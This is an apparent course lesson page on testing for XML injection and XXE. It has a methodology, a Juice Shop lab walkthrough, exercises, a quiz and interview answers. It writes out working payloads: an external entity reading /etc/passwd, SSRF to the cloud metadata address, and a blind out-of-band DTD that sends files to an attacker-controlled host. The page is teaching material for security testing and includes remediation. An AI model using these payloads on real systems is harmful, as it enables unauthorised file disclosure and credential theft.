@@ -1,0 +1,311 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.9 · WSTG-INPV-07 · XML injection and XXE</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.9</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.9 · WSTG-INPV-07</p>
+<h1>XML injection and XXE</h1>
+<p class="subtitle">Break the XML structure, then make the parser fetch files and internal URLs for you.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> probe XML inputs for structural injection, define external entities to read files, and turn XXE into SSRF and out-of-band exfiltration</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/10-XML_Injection/">WSTG-INPV-07 (latest 11.10)</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> XML is everywhere you don't look — SOAP services, SAML assertions, file uploads (DOCX, XLSX and SVG are all XML), REST endpoints that accept <code>application/xml</code>. A parser that resolves external entities turns any of them into file disclosure, SSRF, or denial of service — a classic high-severity finding on "boring" enterprise apps.
+  <strong>Interviews:</strong> "What is XXE and how do you exploit it when the response isn't reflected?" is a staple. Classic entity file-read, XXE-to-SSRF, and blind out-of-band via a parameter-entity external DTD are the three answers that show real depth.
+  <strong>OSCP / engagements:</strong> XXE reads <code>/etc/passwd</code> and internal files and pivots to SSRF — a dependable foothold wherever XML is parsed.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.6, 7.8 &amp; 1.7)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 7.6 you read <code>/etc/passwd</code> with file inclusion. XXE reaches the same file — through what mechanism instead?</li>
+    <li>From 7.8, an SSRF reaches internal URLs. How might an XML parser be turned into an SSRF?</li>
+    <li>From 1.7, which parts of the stack scream "XML is parsed here"?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. An <em>external entity</em> — the XML parser resolves <code>SYSTEM "file:///etc/passwd"</code> and substitutes the file's contents into the document. 2. Define an entity whose SYSTEM URL is <code>http://internal/</code> or the metadata IP — the parser fetches it, which is SSRF via XXE. 3. SOAP/WSDL endpoints, SAML, <code>Content-Type: application/xml</code>, and file uploads of DOCX/XLSX/SVG (all ZIP-wrapped or raw XML).</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: XML that describes how to fetch its own content</h2>
+<p>This lesson has two layers. <strong>XML injection</strong> is the general case: you inject XML metacharacters (<code>&lt;</code>, <code>&gt;</code>, <code>&amp;</code>, <code>'</code>, <code>"</code>, <code>]]&gt;</code>) into data that gets placed into an XML document, breaking out of a node to add or alter structure — much like breaking out of a SQL string. The headline exploit of that class is <strong>XXE — XML External Entity injection</strong>. XML lets a document declare <em>entities</em> (named placeholders) in a DTD, and an <em>external</em> entity can point at a resource with <code>SYSTEM "file:///…"</code> or <code>SYSTEM "http://…"</code>. If the parser resolves external entities — many old defaults do — then a document you supply can make the parser read a local file, request an internal URL (that's SSRF again), or expand recursively until it exhausts memory (denial of service). The parser is, in effect, following instructions you embedded in the data. Your job is to find where XML is parsed, prove the parser resolves entities, and then read files, pivot to internal services, or exfiltrate out-of-band when nothing is reflected.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it wherever the app parses XML.</p>
+<div class="method">
+  <div class="mhead">Test for XML injection &amp; XXE — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify inputs parsed as XML, determine whether injected metacharacters alter the document structure, and whether the parser resolves external entities — enabling local file disclosure, SSRF, out-of-band exfiltration, or denial of service.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>SOAP/WSDL services, SAML assertions, REST endpoints accepting <code>application/xml</code>, RSS/sitemap importers, and file uploads whose formats are XML under the hood — SVG, DOCX, XLSX, PPTX. Tells: a request body that is XML, a <code>Content-Type</code> you can switch to XML, or an API that quietly accepts XML as well as JSON. The stack (from 1.7) says which parser and whether entity resolution is likely on.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>For structural injection, send a metacharacter — a lone <code>&lt;</code>, <code>&gt;</code>, <code>'</code>, <code>"</code> or <code>]]&gt;</code> — in an XML value and watch for a parser error or a changed document. For XXE, declare a harmless <em>internal</em> entity (<code>&lt;!DOCTYPE foo [&lt;!ENTITY test "hello"&gt;]&gt;</code>) and reference <code>&amp;test;</code> in a reflected field; if <code>hello</code> appears, the parser processes your DTD — the precondition for XXE.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Swap the internal entity for an <em>external</em> one: <code>&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;</code> and reference <code>&amp;xxe;</code> in a value that comes back in the response. Repoint it at <code>http://169.254.169.254/</code> or an internal host for XXE-to-SSRF. When nothing is reflected (blind), use an <em>external DTD with parameter entities</em> to exfiltrate a file to a server you control, or trigger an error that embeds the file contents. Try DOCX/SVG/SAML carriers if the raw body is filtered.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Return the contents of a file the parser read (the <code>root:</code> line of <code>/etc/passwd</code>), an internal/metadata response via the entity's URL, or — for blind XXE — the out-of-band interaction carrying the exfiltrated data to your listener. Capture the exact XML you sent and the resolved content.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A hardened parser that rejects the DOCTYPE or resolves no external entities (secure — your <code>&amp;xxe;</code> stays literal or errors); a WAF stripping <code>&lt;!DOCTYPE</code>; a reflected entity name that was never expanded; and an error that looks like XXE but is just malformed-XML rejection. Require actual external content, not just a parser complaint.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've sent structural metacharacters, an internal-entity probe, external file and HTTP entities, blind out-of-band and error-based variants, and tried alternate XML carriers — and the parser rejects DOCTYPEs or resolves no external entities anywhere. That's the secure configuration; record XXE as not present with the vectors you tried.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Disclosure of local files (credentials, keys, source), SSRF into internal services and cloud metadata, out-of-band data exfiltration, and denial of service via entity expansion. On SAML/SSO endpoints, XXE can also undermine authentication — a high-to-critical finding on enterprise stacks.</div></div>
+</div>
+
+<h2><span class="num">03</span>From a broken tag to file read, SSRF and OOB</h2>
+<p>XXE is one idea — an external entity the parser resolves — pointed at different targets. Recognising the variants keeps you systematic when the obvious file-read doesn't reflect.</p>
+<table>
+  <thead><tr><th>Variant</th><th>Entity (as text)</th><th>Outcome</th></tr></thead>
+  <tbody>
+    <tr><td><b>Processing probe</b></td><td><code>&lt;!ENTITY test "hello"&gt;</code> → <code>&amp;test;</code></td><td><code>hello</code> appears ⇒ DTD is processed</td></tr>
+    <tr><td><b>File read</b></td><td><code>&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;</code></td><td>file contents in the response</td></tr>
+    <tr><td><b>XXE → SSRF</b></td><td><code>&lt;!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"&gt;</code></td><td>internal/metadata fetch</td></tr>
+    <tr><td><b>Blind OOB</b></td><td><code>&lt;!ENTITY % ext SYSTEM "http://you/evil.dtd"&gt;</code> (parameter entity)</td><td>exfiltrate a file to your server</td></tr>
+    <tr><td><b>Denial of service</b></td><td>"billion laughs" nested-entity expansion</td><td>parser exhausts memory</td></tr>
+  </tbody>
+</table>
+<p class="muted">The entity must be referenced somewhere that ends up in the response for a classic file-read to reflect — so place <code>&amp;xxe;</code> in a field the app echoes back (a product ID, a name). When nothing reflects, you go blind: an external DTD using <em>parameter entities</em> (<code>%</code>) wraps the file contents into a URL your server receives, and the "billion laughs" nested-entity trick is the DoS variant — demonstrate it carefully, never on production.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="An XML document declares an external entity pointing at a local file; the parser resolves it and substitutes the file contents into the referenced node, which is returned in the response">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">The parser resolves the entity you defined</text>
+
+  <rect x="30" y="36" width="580" height="88" rx="8" fill="var(--accent)" opacity="0.08" stroke="var(--accent)"/>
+  <text x="44" y="55" font-weight="700" fill="var(--accent)" font-size="11">THE XML YOU SEND</text>
+  <text x="44" y="76" font-family="var(--mono)" font-size="11" fill="var(--ink)">&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt; ]&gt;</text>
+  <text x="44" y="98" font-family="var(--mono)" font-size="11" fill="var(--ink)">&lt;stockCheck&gt;&lt;productId&gt;</text>
+  <text x="236" y="98" font-family="var(--mono)" font-size="11" fill="var(--accent)" font-weight="700">&amp;xxe;</text>
+  <text x="274" y="98" font-family="var(--mono)" font-size="11" fill="var(--ink)">&lt;/productId&gt;&lt;/stockCheck&gt;</text>
+  <text x="44" y="116" fill="var(--muted)" font-size="10.5">the entity is referenced in a field the app echoes back</text>
+
+  <text x="320" y="146" text-anchor="middle" fill="var(--muted)" font-size="16">↓ parser reads the file &amp; substitutes it for &amp;xxe;</text>
+
+  <g>
+    <rect x="30" y="158" width="275" height="52" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="167" y="178" text-anchor="middle" font-weight="700" font-size="11.5">file:///etc/passwd</text>
+    <text x="167" y="195" text-anchor="middle" fill="var(--muted)" font-size="10">→ root:x:0:0:... in the response</text>
+  </g>
+  <g>
+    <rect x="335" y="158" width="275" height="52" rx="6" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="472" y="178" text-anchor="middle" font-weight="700" font-size="11.5">http://169.254.169.254/</text>
+    <text x="472" y="195" text-anchor="middle" fill="var(--muted)" font-size="10">→ XXE becomes SSRF (lesson 7.8)</text>
+  </g>
+
+  <rect x="30" y="224" width="580" height="58" rx="6" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="244" text-anchor="middle" font-weight="700">No reflection? Go blind (OOB)</text>
+  <text x="320" y="262" text-anchor="middle" fill="var(--muted)" font-size="10.5">an external DTD with parameter entities (%) wraps the file into a URL your server receives</text>
+  <text x="320" y="276" text-anchor="middle" fill="var(--muted)" font-size="10.5">same out-of-band proof you used for blind command injection (7.5) and SSRF (7.8)</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — XXE file read via Juice Shop's XML upload</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop on <code>localhost:3000</code> (Docker via <code>wsl</code> if needed). Juice Shop's <em>file-complaint</em> upload accepts an XML file and parses it server-side — a real XXE sink. Craft the XML in a local file and upload it with <code>curl.exe</code> (you'll need a login token). The PortSwigger XXE labs use a <code>Content-Type: application/xml</code> stock-check body — the same payloads apply, just in the request body instead of a file.</p></div>
+
+<ol class="steps">
+  <li><b>Find where XML is parsed</b>
+<pre><code><span class="c"># confirm the complaint upload accepts and parses an .xml file server-side</span>
+curl.exe -s -X POST "http://localhost:3000/file-upload" -H "Authorization: Bearer &lt;token&gt;" -F "file=@benign.xml;type=application/xml"</code></pre>
+<p class="explain">XXE needs a parser. Juice Shop parses uploaded XML on the complaint form; a well-formed file that's accepted (not rejected as the wrong type) confirms you're feeding a real XML parser. PortSwigger's labs instead take XML in the request body — switch the <code>Content-Type</code> to <code>application/xml</code> there.</p></li>
+
+  <li><b>Prove the parser processes your DTD (beat 3)</b>
+<pre><code><span class="c"># benign internal entity — if &amp;test; expands to "hello", your DTD is processed</span>
+<span class="c"># file contents of probe.xml:</span>
+&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY test "hello-xxe"&gt; ]&gt;
+&lt;order&gt;&lt;item&gt;&amp;test;&lt;/item&gt;&lt;/order&gt;</code></pre>
+<p class="explain">Before reaching for files, confirm the parser expands entities at all. If <code>hello-xxe</code> comes back where <code>&amp;test;</code> was, DTD processing is enabled — the one precondition for XXE. A hardened parser would reject the <code>DOCTYPE</code> or leave <code>&amp;test;</code> unexpanded.</p></li>
+
+  <li><b>Read a local file with an external entity (the payload)</b>
+<pre><code><span class="c"># swap the internal entity for an external one pointing at a local file</span>
+&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt; ]&gt;
+&lt;order&gt;&lt;item&gt;&amp;xxe;&lt;/item&gt;&lt;/order&gt;</code></pre>
+<p class="explain"><code>SYSTEM "file:///etc/passwd"</code> tells the parser to read that file and substitute its contents for <code>&amp;xxe;</code>. Because <code>&amp;xxe;</code> sits in a field the app echoes, the file comes back in the response — the <code>root:x:0:0:</code> line is your proof of local file disclosure.</p></li>
+
+  <li><b>Turn XXE into SSRF (ties to 7.8)</b>
+<pre><code><span class="c"># repoint the entity at an internal/metadata URL — the parser fetches it</span>
+&lt;!DOCTYPE foo [ &lt;!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"&gt; ]&gt;</code></pre>
+<p class="explain">An external entity with an <code>http://</code> SYSTEM URL makes the parser issue a request — that's SSRF reached through XXE. On a cloud host this hits the metadata service for IAM credentials; internally it reaches admin services, exactly the pivot from 7.8. The two bugs chain naturally.</p></li>
+
+  <li><b>Go blind with an out-of-band DTD (beat 4)</b>
+<pre><code><span class="c"># when nothing reflects: host evil.dtd, use parameter entities to exfiltrate a file</span>
+<span class="c"># local upload references your external DTD:</span>
+&lt;!DOCTYPE foo [ &lt;!ENTITY % ext SYSTEM "http://&lt;your-ip&gt;/evil.dtd"&gt; %ext; ]&gt;
+<span class="c"># evil.dtd wraps the file contents into a URL your server logs</span></code></pre>
+<p class="explain">When the response never echoes your entity, you exfiltrate out-of-band: a parameter entity (<code>%</code>) pulls in your external DTD, which reads a file and embeds it in a URL requested from your server — the same out-of-band proof you used for blind command injection (7.5) and SSRF (7.8). The data arrives in your listener's logs.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">The parser expanded your entity and read <code>/etc/passwd</code>, so you have an XXE finding — document the XML you sent, the reflected file contents, and the SSRF/OOB variants that apply. Had the parser rejected the <code>DOCTYPE</code>, left <code>&amp;test;</code> unexpanded, and resolved no external entity across raw-body, file-upload and DOCX/SVG carriers, you'd record XXE as not present — the secure, entity-disabled configuration — with the vectors you tried.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the XXE payloads</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='&lt;!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'>
+    <p class="task-text"><b>1.</b> Write the DOCTYPE that declares an external entity to read a local file.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"<!DOCTYPE|&lt;!DOCTYPE", "ok":"Declares a DOCTYPE", "miss":"Start with a <!DOCTYPE ... [ ... ]>"},
+        {"re":"<!ENTITY|&lt;!ENTITY", "ok":"Defines an entity", "miss":"Define an entity with <!ENTITY"},
+        {"re":"SYSTEM", "ok":"Makes it an external entity", "miss":"Use the SYSTEM keyword for an external entity"},
+        {"re":"file://|etc/passwd", "ok":"Targets a local file", "miss":"Point it at a file like file:///etc/passwd"} ]
+    </script>
+    <p class="model-note">The <code>SYSTEM</code> keyword is what makes the parser fetch an external resource rather than use an inline value.</p>
+  </div>
+  <div class="task" data-model="<stockCheck><productId>&xxe;</productId></stockCheck>">
+    <p class="task-text"><b>2.</b> Write the body that references your entity in a field the app echoes back.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"&xxe;|&[a-z]+;", "ok":"References the entity", "miss":"Reference your entity with &xxe;"},
+        {"re":"<[a-z]", "ok":"Places it inside an XML element", "miss":"Put the reference inside an element"},
+        {"re":">", "ok":"Closes the element", "miss":"Close the XML element" } ]
+    </script>
+    <p class="model-note">The entity only reflects if it's referenced where the application returns the value.</p>
+  </div>
+  <div class="task" data-model='<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">'>
+    <p class="task-text"><b>3.</b> Write an entity that turns XXE into SSRF against the cloud metadata service.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"<!ENTITY|&lt;!ENTITY", "ok":"Defines an entity", "miss":"Define an entity with <!ENTITY"},
+        {"re":"SYSTEM", "ok":"External entity", "miss":"Use SYSTEM to make it external"},
+        {"re":"https?://|169\\.254\\.169\\.254", "ok":"Points at an internal/metadata URL", "miss":"Use an http:// URL such as the metadata IP"} ]
+    </script>
+    <p class="model-note">An <code>http://</code> SYSTEM URL makes the parser issue the request — XXE and SSRF chained.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. What is an XML external entity (XXE)?</p>
+    <ol class="q-options">
+      <li>A way to compress XML documents</li>
+      <li>A DTD entity whose <code>SYSTEM</code> URL the parser resolves, so it fetches a file or URL</li>
+      <li>A JavaScript object embedded in XML</li>
+      <li>A mandatory header on every SOAP request</li>
+    </ol>
+    <div class="q-explain">External entities point at resources via <code>SYSTEM "file:///…"</code> or <code>"http://…"</code>; if the parser resolves them, your document makes it read files or make requests.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. Before trying to read a file, what's the sensible first XXE probe?</p>
+    <ol class="q-options">
+      <li>A harmless internal entity (<code>&amp;test;</code>→"hello") to confirm the parser processes your DTD</li>
+      <li>The billion-laughs DoS payload</li>
+      <li>A <code>UNION SELECT</code> in the XML</li>
+      <li>An <code>alert(1)</code> inside a tag</li>
+    </ol>
+    <div class="q-explain">If a benign internal entity expands, DTD processing is on — the precondition for XXE. Only then do you escalate to external file/URL entities.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. Your classic file-read entity doesn't appear in the response. Why, and what next?</p>
+    <ol class="q-options">
+      <li>XXE is impossible on this app; stop</li>
+      <li>You must use HTTPS for the upload</li>
+      <li>The file is too large to read</li>
+      <li>Nothing reflects the entity — go blind with an out-of-band external DTD using parameter entities</li>
+    </ol>
+    <div class="q-explain">Classic XXE needs the entity referenced in reflected output. When nothing reflects, blind XXE exfiltrates the file to a server you control via a parameter-entity external DTD.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">4. How does XXE become SSRF?</p>
+    <ol class="q-options">
+      <li>By adding a <code>Host</code> header to the XML</li>
+      <li>By base64-encoding the document</li>
+      <li>By pointing the external entity's <code>SYSTEM</code> URL at an internal/metadata address so the parser fetches it</li>
+      <li>XXE and SSRF are unrelated</li>
+    </ol>
+    <div class="q-explain">An entity with an <code>http://</code> SYSTEM URL makes the parser issue a server-side request — SSRF reached through the XML parser, including the cloud metadata endpoint.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. You send an external entity and get a "DOCTYPE not allowed" error. What does that mean?</p>
+    <ol class="q-options">
+      <li>Confirmed XXE with file read</li>
+      <li>The parser is hardened against DTDs — likely the secure configuration, not a finding</li>
+      <li>You must retry 50 times</li>
+      <li>The server is running Windows</li>
+    </ol>
+    <div class="q-explain">Rejecting the DOCTYPE or disabling external entities is exactly the recommended fix. Require real external content before claiming XXE — a block is a negative, not a positive.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 7.6)</span> XXE and file inclusion both read <code>/etc/passwd</code>. What's the difference in mechanism?</p>
+    <ol class="q-options">
+      <li>Inclusion reaches the file through an <code>include()</code>/path; XXE reaches it through the XML parser resolving an external entity</li>
+      <li>They are identical</li>
+      <li>XXE only works on Windows</li>
+      <li>Inclusion needs a cloud host; XXE doesn't</li>
+    </ol>
+    <div class="q-explain">Same target, different sink: file inclusion abuses a file-loading parameter, XXE abuses the XML parser's external-entity resolution. Both end at arbitrary file read.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 7.8)</span> Why is the SSRF lesson directly useful once you confirm XXE?</p>
+    <ol class="q-options">
+      <li>It isn't — they're separate</li>
+      <li>SSRF tells you which XML parser to use</li>
+      <li>XXE can only ever read files, never make requests</li>
+      <li>XXE-to-SSRF reuses the same internal/metadata targets and OOB confirmation from 7.8</li>
+    </ol>
+    <div class="q-explain">An <code>http://</code> external entity is an SSRF trigger, so the targets (localhost, internal services, <code>169.254.169.254</code>) and the out-of-band proof carry straight over from 7.8.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is XXE and what's the root cause?</p>
+  <p class="ivsay">"XXE is XML External Entity injection: XML lets a document declare entities in a DTD, and an external entity can point at a file or URL with <code>SYSTEM</code>. If the parser resolves external entities — which many old defaults do — a document I supply makes the parser read local files, fetch internal URLs, or expand recursively for DoS. The root cause is a parser configured to process DTDs and external entities on untrusted input."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test an XML endpoint for XXE?</p>
+  <p class="ivsay">"I find where XML is parsed — SOAP, SAML, <code>application/xml</code> bodies, SVG/DOCX uploads. I first prove DTD processing with a benign internal entity, then swap in an external entity reading <code>file:///etc/passwd</code> referenced in a reflected field. I repoint it at <code>http://169.254.169.254/</code> for XXE-to-SSRF, and when nothing reflects I go blind with a parameter-entity external DTD that exfiltrates the file to my server. I confirm with actual file contents or an out-of-band hit."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">The parser throws an error on your DOCTYPE. Finding or not?</p>
+  <p class="ivsay">"That's usually a <em>negative</em>. Rejecting the DOCTYPE, or resolving no external entities, is the recommended hardening — so a 'DOCTYPE not allowed' error means the parser is secure in that respect, not that I've found XXE. I require real external content — file bytes in the response or an out-of-band callback — before I call it. A malformed-XML rejection looks superficially similar but proves nothing was resolved."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How is XXE fixed?</p>
+  <p class="ivsay">"Disable DTD processing and external entity resolution in the parser — that's the definitive fix and most modern libraries let you turn it off in one or two settings, or ship it off by default. If DTDs are genuinely needed, disable only external general and parameter entities. As defence in depth, validate and allowlist the XML you accept, patch the parser, and run it with least privilege and restricted egress so a residual XXE can't read sensitive files or reach the metadata service."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">An upload accepts DOCX files and you suspect XXE, but the raw XML body is filtered. How do you proceed?</p>
+  <p class="ivsay">"A DOCX is a ZIP of XML parts, so I craft the XXE inside one of those parts — typically <code>word/document.xml</code> — repackage the DOCX, and upload it; the server unzips and parses it, resolving my entity even though the raw body was filtered. The same trick works with SVG and XLSX. I confirm with a reflected file read or, if the processing is blind, an out-of-band exfiltration DTD. The carrier changes; the XXE payload doesn't."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 2–3 and paste the response where <code>&amp;xxe;</code> expanded to <code>/etc/passwd</code>. We'll build the blind out-of-band DTD together for a no-reflection target, try the DOCX/SVG carrier trick, and write "XXE enabling local file disclosure and SSRF" up in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/10-XML_Injection/">WSTG-INPV-07 — Testing for XML Injection</a> (latest numbering 11.10). ~12 minutes. Read the entity and external-entity sections against the variants table above; the structural-injection (tag-breaking) part is the general case that XXE specialises. <span class="muted">(The "latest" guide numbers XML Injection as section 10.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-retrieve-files">Exploiting XXE using external entities to retrieve files</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/xxe/lab-exploiting-xxe-to-perform-ssrf">Exploiting XXE to perform SSRF attacks</a> <span class="lvl lvl-A">Apprentice</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/xxeinjection">XXE Injection</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0008-server-side-request-forgery.html">← 7.8 · Server-side request forgery</a>
+  <a href="0010-ldap-xpath-ssi-mail-injection.html">Next: 7.10 · LDAP, XPath, SSI &amp; mail injection →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
